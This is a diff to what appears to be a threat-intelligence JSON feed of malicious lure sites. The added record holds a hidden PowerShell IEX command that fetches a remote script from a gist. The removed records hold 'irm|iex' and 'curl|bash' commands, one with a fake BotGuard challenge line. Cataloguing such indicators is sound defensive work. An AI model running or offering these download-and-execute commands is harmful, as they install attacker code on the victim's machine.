@@ -1,5 +1,30 @@
 [
   {
+    "UrlDomain": "www.pcupdate.click",
+    "DeliveryUrl": [
+      "gist.githubusercontent.com"
+    ],
+    "PayloadUrl": [
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1",
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoo"
+    ],
+    "IP": [
+      "216.198.79.1"
+    ],
+    "Related": [
+      {
+        "Value": "usercontent.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell -ExecutionPolicy Bypass -w hidden -c \\\"IEX (New-Object Net.WebClient).DownloadString('https://gist[.]githubusercontent[.]com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1')\\\"\",",
+    "ResolvedDownloadUrl": [
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1"
+    ],
+    "ReportId": "cmxddxjeh000m0omllww979nt",
+    "ScannedAt": "2026-12-07T14:48:07.094000+00:00"
+  },
+  {
     "UrlDomain": "www.biletfit.com",
     "DeliveryUrl": [
       "woodland-furniture.com"
@@ -5115,39 +5140,5 @@
     ],
     "ReportId": "cmx4xwtx101rt0omlt2kxoc9j",
     "ScannedAt": "2026-12-01T16:57:30.819000+00:00"
-  },
-  {
-    "UrlDomain": "casos.acgeonline.org",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/9d9852bdb5585567"
-    ],
-    "IP": [
-      "77.37.83.81"
-    ],
-    "Related": [],
-    "Payload": "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/9d9852bdb5585567"
-    ],
-    "ReportId": "cmx4sw78x019d0omlc5gfwn1x",
-    "ScannedAt": "2026-12-01T14:37:03.335000+00:00"
-  },
-  {
-    "UrlDomain": "mipmicroscopia.com.br",
-    "DeliveryUrl": [
-      "asijov9z.artiglobe.com"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "187.1.138.12"
-    ],
-    "Related": [],
-    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z[.]artiglobe[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx4sp62c012g0omlcgmc9h9w",
-    "ScannedAt": "2026-12-01T14:31:35.240000+00:00"
   }
 ]
